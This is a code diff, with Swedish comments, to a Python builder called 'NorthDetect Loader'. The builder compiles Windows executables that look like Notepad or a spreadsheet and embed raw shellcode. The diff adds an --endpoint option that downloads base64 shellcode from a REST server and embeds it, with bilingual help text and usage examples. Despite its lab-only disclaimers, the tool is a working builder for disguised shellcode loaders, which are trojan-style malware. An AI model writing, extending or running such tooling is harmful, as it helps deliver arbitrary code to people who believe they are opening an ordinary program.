@@ -59,6 +59,10 @@ class BuildError(Exception):
     """Ett fel som användaren kan rätta till. Meddelandet visas i gränssnittet."""
 
 
+REFERENCE_WITH_PAYLOAD = ("En referensversion har ingen last. Välj antingen --reference, --payload "
+                          "eller --endpoint.")
+
+
 def compilers() -> tuple[str, str] | None:
     """Söker MinGW-w64 x64. Returnerar (gcc, windres) eller None."""
     for gcc, windres in (("x86_64-w64-mingw32-gcc", "x86_64-w64-mingw32-windres"), ("gcc", "windres")):
@@ -146,12 +150,13 @@ def _run(command: list[str], folder: Path) -> None:
 
 
 def build(skin: str, output: Path, payload: Path | None = None, icon: Path | None = None,
-          reference: bool = False) -> Path:
+          reference: bool = False, payload_data: bytes | None = None) -> Path:
     """Bygger exe-filen och returnerar sökvägen till den.
 
-    Utan payload bäddas demolasten från src/payload_demo.h in. Med en lastfil
-    bäddas dess bytes in oförändrade. Med reference=True blir det en
-    referensversion: samma fönster, men ingen last och ingen lasttråd.
+    Utan payload bäddas demolasten från src/payload_demo.h in. Med en lastfil,
+    eller med payload_data (lastens bytes, till exempel från en endpoint), bäddas
+    bytes in oförändrade. Med reference=True blir det en referensversion: samma
+    fönster, men ingen last och ingen lasttråd.
     """
     if skin not in SKINS:
         raise BuildError(f"Okänt skal: {skin}. Välj bland: {', '.join(SKINS)}.")
@@ -159,8 +164,8 @@ def build(skin: str, output: Path, payload: Path | None = None, icon: Path | Non
     if output.suffix.lower() != ".exe" or not NAME_PATTERN.fullmatch(stem) or stem.lower() in RESERVED_NAMES:
         raise BuildError("Filnamnet måste sluta med .exe och får innehålla bokstäver, siffror, "
                          "mellanslag, - och _. Det får inte vara ett reserverat namn som CON eller NUL.")
-    if reference and payload is not None:
-        raise BuildError("En referensversion har ingen last. Välj antingen --reference eller --payload.")
+    if reference and (payload is not None or payload_data is not None):
+        raise BuildError(REFERENCE_WITH_PAYLOAD)
 
     tools = compilers()
     if tools is None:
@@ -182,10 +187,11 @@ def build(skin: str, output: Path, payload: Path | None = None, icon: Path | Non
     with tempfile.TemporaryDirectory(prefix="decoy-loader-") as work:
         work = Path(work)
         if not reference:
-            if payload is None:
+            data = payload.read_bytes() if payload is not None else payload_data
+            if data is None:
                 shutil.copyfile(DEMO_PAYLOAD, work / "payload.h")
             else:
-                write_payload_header(payload.read_bytes(), work / "payload.h")
+                write_payload_header(data, work / "payload.h")
         # Utan egen ikon följer skalets standardikon med.
         shutil.copyfile(icon if icon is not None else DEFAULT_ICONS[skin], work / "app.ico")
         (work / "app.manifest").write_text(manifest_text(output.name), encoding="utf-8")
@@ -336,11 +342,14 @@ TEXT = {
         "about": "NorthDetect Loader is a loader for education, security research and lab testing "
                  "with written permission. It builds a harmless demonstration program that opens "
                  "Calculator and nothing else. In an isolated lab, --payload gives a payload of "
-                 "your own.",
+                 "your own, and --endpoint fetches one from a REST endpoint that answers with JSON.",
         "skin": "which program the window looks like (default: notes)",
         "out": "path of the program to build (default: the program's name in the current folder)",
         "payload": "raw shellcode in a .bin file, for an isolated lab only. Without it the demo "
                    "payload is used",
+        "endpoint": "a REST endpoint (http:// or https://) that answers with JSON, "
+                    "{\"payload\": \"<shellcode in base64>\"}. The payload is fetched with requests "
+                    "and embedded, for an isolated lab only",
         "icon": ".ico file as the program's icon",
         "reference": "build the reference version: the same window, without payload and shellcode",
         "lang": "language of the help menu and the messages (default: en)",
@@ -348,8 +357,9 @@ TEXT = {
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # the notepad\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # lab only: a payload of your own\n"
+                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # the payload from a REST endpoint\n"
                     "  python build_loader.py                                          # the window",
-        "ok": "[ OK  ]", "info": "[INFO ]", "fail": "[FAIL ]",
+        "ok": "[ OK  ]", "info": "[INFO ]", "fail": "[FAIL ]", "endpoint_ok": "Payload from the endpoint",
         "building": "Building", "built": "Built", "file": "File", "size": "Size",
     },
     "sv": {
@@ -358,11 +368,15 @@ TEXT = {
         "about": "NorthDetect Loader är en loader för utbildning, säkerhetsforskning och "
                  "labbtester med skriftligt tillstånd. Den bygger ett ofarligt "
                  "demonstrationsprogram som öppnar Kalkylatorn och gör ingenting annat. I en "
-                 "isolerad labb kan --payload ge en egen last.",
+                 "isolerad labb kan --payload ge en egen last, och --endpoint hämta den från en "
+                 "REST-endpoint som svarar med JSON.",
         "skin": "vilket program fönstret ska se ut som (standard: notes)",
         "out": "sökväg till programmet som byggs (standard: programmets namn i aktuell mapp)",
         "payload": "rå shellcode i en .bin-fil, endast för isolerad labb. Utan detta används "
                    "demolasten",
+        "endpoint": "en REST-endpoint (http:// eller https://) som svarar med JSON, "
+                    "{\"payload\": \"<shellcode i base64>\"}. Lasten hämtas med requests och "
+                    "bäddas in, endast för isolerad labb",
         "icon": ".ico-fil som programmets ikon",
         "reference": "bygg en referensversion: samma fönster, men utan last och shellcode",
         "lang": "språk i hjälpmenyn och meddelandena (standard: en)",
@@ -370,8 +384,9 @@ TEXT = {
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # anteckningar\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # endast labb: en egen last\n"
+                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # lasten från en REST-endpoint\n"
                     "  python build_loader.py                                          # fönstret",
-        "ok": "[KLART]", "info": "[INFO ]", "fail": "[FEL  ]",
+        "ok": "[KLART]", "info": "[INFO ]", "fail": "[FEL  ]", "endpoint_ok": "Last från endpointen",
         "building": "Bygger", "built": "Byggde", "file": "Fil", "size": "Storlek",
     },
 }
@@ -512,6 +527,53 @@ def report_built(path: Path, language: str = "en") -> None:
         print(f"{label:<9}{value}")
 
 
+ENDPOINT_KEY = "payload"             # fältet med lasten i endpointens JSON, i base64
+ENDPOINT_LIMIT = 16 * 1024 * 1024    # största tillåtna svar från en endpoint, i bytes
+
+
+def demo_payload_bytes() -> bytes:
+    """Demolastens bytes, lästa ur src/payload_demo.h som C läser strängen."""
+    return bytes(int(value, 16) for value in re.findall(r"\\x([0-9a-f]{2})", DEMO_PAYLOAD.read_text()))
+
+
+def endpoint_payload(url: str) -> bytes:
+    """Lasten från en REST-endpoint: GET med requests, JSON, fältet `payload` i base64.
+
+    Detta är verktygets enda nätverkstrafik, och bara med --endpoint. Det byggda
+    programmet blir detsamma som med --payload: det öppnar ingen anslutning.
+    """
+    try:
+        import base64  # importeras här, som requests: utan --endpoint behövs inget av dem
+        import requests
+    except ImportError as error:
+        raise BuildError("Python-paketet requests saknas. Installera det med: pip install requests") from error
+
+    if not url.lower().startswith(("http://", "https://")):
+        raise BuildError("Endpointen måste börja med http:// eller https://: " + url)
+    try:
+        answer = requests.get(url, timeout=10)
+    except requests.exceptions.RequestException as error:
+        raise BuildError(f"Endpointen kunde inte nås: {url} ({type(error).__name__})") from error
+    if answer.status_code != 200:
+        raise BuildError(f"Endpointen svarade med status {answer.status_code}: {url}")
+    if len(answer.content) > ENDPOINT_LIMIT:
+        raise BuildError(f"Svaret från endpointen är större än {ENDPOINT_LIMIT // (1024 * 1024)} MiB.")
+    try:
+        document = answer.json()
+    except ValueError as error:
+        raise BuildError(f"Endpointen returnerade ingen JSON: {url}") from error
+    value = document.get(ENDPOINT_KEY) if isinstance(document, dict) else None
+    if not isinstance(value, str):
+        raise BuildError(f'JSON från endpointen saknar fältet "{ENDPOINT_KEY}" med lasten som en sträng.')
+    try:
+        data = base64.b64decode(value, validate=True)
+    except ValueError as error:  # binascii.Error är en underklass till ValueError
+        raise BuildError(f'Fältet "{ENDPOINT_KEY}" är inte base64.') from error
+    if not data:
+        raise BuildError(f"Lasten från endpointen är tom: {url}")
+    return data
+
+
 def main(argv: list[str] | None = None) -> int:
     arguments = list(sys.argv[1:]) if argv is None else argv
     language = language_of(arguments)
@@ -534,6 +596,7 @@ def main(argv: list[str] | None = None) -> int:
     parser.add_argument("--skin", choices=list(SKINS), default="notes", help=texts["skin"])
     parser.add_argument("--out", help=texts["out"])
     parser.add_argument("--payload", help=texts["payload"])
+    parser.add_argument("--endpoint", help=texts["endpoint"])
     parser.add_argument("--icon", help=texts["icon"])
     parser.add_argument("--reference", action="store_true", help=texts["reference"])
     parser.add_argument("--lang", choices=list(TEXT), default="en", help=texts["lang"])
@@ -541,13 +604,21 @@ def main(argv: list[str] | None = None) -> int:
     args = parser.parse_args(arguments)
 
     try:
+        if args.endpoint and args.payload:  # kontrollerna kommer före hämtningen
+            raise BuildError("Välj antingen --payload eller --endpoint.")
+        if args.endpoint and args.reference:
+            raise BuildError(REFERENCE_WITH_PAYLOAD)
+        payload_data = endpoint_payload(args.endpoint) if args.endpoint else None
+        if payload_data is not None:
+            report("ok", f"{texts['endpoint_ok']} {args.endpoint}: {len(payload_data)} bytes", language)
         default = DEFAULT_NAMES[args.skin]
         if args.reference:
             default = f"{Path(default).stem}-reference.exe"
         output = Path(args.out or default)
         report("info", f"{texts['building']} {output}", language)
         build(args.skin, output, Path(args.payload) if args.payload else None,
-              Path(args.icon) if args.icon else None, reference=args.reference)
+              Path(args.icon) if args.icon else None, reference=args.reference,
+              payload_data=payload_data)
     except BuildError as error:
         report_failure(error, language)
         return 2
